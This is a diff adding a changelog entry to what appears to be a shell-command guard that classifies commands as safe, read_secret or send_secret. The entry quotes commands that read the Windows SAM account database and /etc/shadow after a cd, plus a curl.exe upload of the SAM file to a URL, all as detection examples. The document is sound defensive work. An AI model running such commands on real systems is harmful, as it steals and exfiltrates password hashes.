@@ -6,6 +6,21 @@ a caller is here, what it changes inside a guard is in the commits.
 
 ## Unreleased
 
+- `milo-guards-shell`: a key or a credential the system keeps, named after a
+  `cd` to a folder only known when it runs, is read as the word that spells the
+  folder and then the name is, in PowerShell and cmd
+  ([#461](https://github.com/camiloazula/milo-guards/issues/461)). `cd $x;
+  Get-Content Windows\System32\config\SAM`, `cd $x; cd sub; Get-Content
+  ..\System32\config\SAM` and `cd %X% && type Windows\System32\config\SAM`
+  were `safe`; they are `read_secret`, "reads the Windows account database", as
+  `Get-Content $x\Windows\System32\config\SAM` is, and `cd $x; Get-Content
+  etc/shadow` of a PowerShell on a POSIX machine is `read_secret`, "reads the
+  system's password hashes". `cd $x; curl.exe -T Windows\System32\config\SAM
+  URL` is `send_secret`, where the word `$x\Windows\System32\config\SAM`
+  is `unknown`. One name of three (`cd $x; Get-Content config\SAM`) and a name
+  that is no secret stay `safe`. A POSIX shell does not read `cat "$X"/etc/shadow`
+  this way yet, so `cd "$X" && cat etc/shadow` stays `safe` too. No everyday
+  answer moves.
 - `milo-guards-shell`: a relative script, a library or file a Ruby tool loads
   and the project of a folder, after a `cd`, are judged from the folder the `cd`
   moved to, as the same path written out is
